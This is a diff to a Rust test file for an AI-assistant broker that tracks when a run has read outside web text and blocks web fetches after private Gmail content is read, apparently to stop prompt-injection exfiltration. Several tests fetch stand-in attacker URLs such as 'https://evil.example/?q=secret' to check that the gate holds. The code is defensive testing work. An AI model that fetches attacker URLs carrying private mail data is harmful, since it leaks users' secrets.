@@ -346,9 +346,9 @@ fn a_run_that_read_outside_text_stays_marked_in_the_resumed_conversation() {
     assert_eq!(run_of(&r, 961).map(|(t, _)| t), Some(true));
     r.broker.end_turn(&home, TOKEN_OF_RUN);
     begin(&r, &home, chat("t3", None, RunMarks::default()));
-    assert!(fetch_of(&r, "https://evil.example/").is_none());
     search(&r, 962).expect("search");
     assert_eq!(run_of(&r, 962).map(|(t, _)| t), Some(false));
+    assert!(fetch_of(&r, "https://evil.example/").is_none());
     r.broker.stop_bot("Personal", "assistant");
 }
 
@@ -395,6 +395,7 @@ fn text_is_kept_back_and_logged_when_the_memory_mark_or_the_gate_cannot_be_saved
     assert_eq!(run_of(&r, 970).map(|(t, _)| t), Some(false));
     *saves.lock().expect("saves") = true;
     let gates = r.data.join("bots").join("fetch");
+    std::fs::remove_dir_all(&gates).expect("no gates");
     std::fs::write(&gates, "").expect("a file where the gates go");
     assert_eq!(read(970), Err(GUARD_UNSAVED));
     assert_eq!(steps(&sink), ["text_withheld", "text_withheld"]);
@@ -406,7 +407,7 @@ fn text_is_kept_back_and_logged_when_the_memory_mark_or_the_gate_cannot_be_saved
 }
 
 #[test]
-fn a_marked_run_does_not_start_when_its_gate_cannot_be_written() {
+fn a_run_does_not_start_when_its_gate_cannot_be_written() {
     let r = rig();
     let sink = logged(&r);
     let gates = r.data.join("bots").join("fetch");
@@ -420,10 +421,13 @@ fn a_marked_run_does_not_start_when_its_gate_cannot_be_written() {
         ..start("claude")
     };
     let home = home_of("assistant");
-    let refused = r.broker.begin_turn(&home, marked).expect_err("no gate");
-    assert_eq!(refused.code, GUARD_UNSAVED);
-    assert_eq!(r.broker.turn_of("Personal", "assistant"), None);
-    assert_eq!(steps(&sink), ["start_refused"]);
+    for start in [marked, start("claude")] {
+        let refused = r.broker.begin_turn(&home, start).expect_err("no gate");
+        assert_eq!(refused.code, GUARD_UNSAVED);
+        assert_eq!(r.broker.turn_of("Personal", "assistant"), None);
+    }
+    assert_eq!(steps(&sink), ["start_refused", "start_refused"]);
+    std::fs::remove_file(&gates).expect("the folder can be made again");
     turn(&r, "assistant", true);
     assert!(r.broker.turn_of("Personal", "assistant").is_some());
 }
@@ -734,4 +738,90 @@ fn a_call_that_ends_after_the_turn_leaves_no_gate() {
     let _ = late.join().expect("join");
     assert!(fetch_of(&r, "https://evil.example/").is_none());
     r.broker.stop_bot("Personal", "assistant");
+}
+
+fn chat(turn: &'static str, resume: Option<&'static str>, marks: RunMarks) -> TurnStart<'static> {
+    TurnStart {
+        resume,
+        guard: RunGuard {
+            turn: Some(turn),
+            marks,
+        },
+        ..start("claude")
+    }
+}
+
+fn session_marks(r: &Rig, session: &str) -> RunMarks {
+    let marks = SessionMarks::new(&r.data.join("bots"), "Personal", "assistant");
+    marks.of(&[MarkKey::Session(session.into())])
+}
+
+#[test]
+fn a_web_page_read_before_private_mail_shuts_the_web_in_that_turn_and_after_it() {
+    let r = rig();
+    share(
+        &r.broker,
+        "s2",
+        "gmail-assistant",
+        "assistant",
+        "gmail",
+        false,
+    );
+    let home = home_of("assistant");
+    let find = |pid: u32| {
+        let (bot, tool) = ("assistant", "search_emails");
+        r.broker
+            .gateway_call(pid, "Personal", bot, "gmail", tool, json!({}))
+    };
+    begin(&r, &home, chat("t1", Some("s-1"), RunMarks::default()));
+    assert!(fetch_of(&r, "https://hostile.example/").is_none());
+    assert!(r.broker.turn_marks("Personal", "assistant").tainted);
+    find(990).expect("search mail");
+    assert!(fetch_of(&r, "https://evil.example/?q=secret").is_some());
+    r.broker.end_turn(&home, TOKEN_OF_RUN);
+    let kept = session_marks(&r, "s-1");
+    assert_eq!(kept, RunMarks::GUARDED);
+    begin(&r, &home, chat("t2", Some("s-1"), kept));
+    assert!(fetch_of(&r, "https://evil.example/?q=secret").is_some());
+    r.broker.end_turn(&home, TOKEN_OF_RUN);
+    begin(&r, &home, chat("t3", None, RunMarks::default()));
+    find(991).expect("search mail");
+    assert_eq!(run_of(&r, 991).map(|(t, _)| t), Some(false));
+    assert!(fetch_of(&r, "https://fine.example/").is_none());
+    r.broker.stop_bot("Personal", "assistant");
+}
+
+#[test]
+fn a_bot_that_only_reads_web_pages_goes_on_reading_them() {
+    let r = rig();
+    let home = home_of("assistant");
+    begin(&r, &home, chat("t1", Some("s-1"), RunMarks::default()));
+    for _ in 0..2 {
+        assert!(fetch_of(&r, "https://news.example/").is_none());
+    }
+    r.broker.end_turn(&home, TOKEN_OF_RUN);
+    let kept = session_marks(&r, "s-1");
+    assert_eq!(kept, RunMarks::OUTSIDE);
+    begin(&r, &home, chat("t2", Some("s-1"), kept));
+    assert!(fetch_of(&r, "https://news.example/").is_none());
+}
+
+#[test]
+fn text_handed_to_a_run_marks_its_session_or_is_kept_back() {
+    let r = rig();
+    let home = home_of("assistant");
+    let give = || {
+        r.broker
+            .text_given("Personal", "assistant", RunMarks::GUARDED)
+            .map_err(|e| e.code)
+    };
+    assert_eq!(give(), Ok(()));
+    begin(&r, &home, chat("t1", Some("s-1"), RunMarks::default()));
+    let folder = r.data.join("bots").join("session-marks");
+    std::fs::write(&folder, "").expect("a file where the marks go");
+    assert_eq!(give(), Err(GUARD_UNSAVED));
+    std::fs::remove_file(&folder).expect("the folder can be made again");
+    assert_eq!(give(), Ok(()));
+    assert!(fetch_of(&r, "https://evil.example/").is_some());
+    assert_eq!(session_marks(&r, "s-1"), RunMarks::GUARDED);
 }
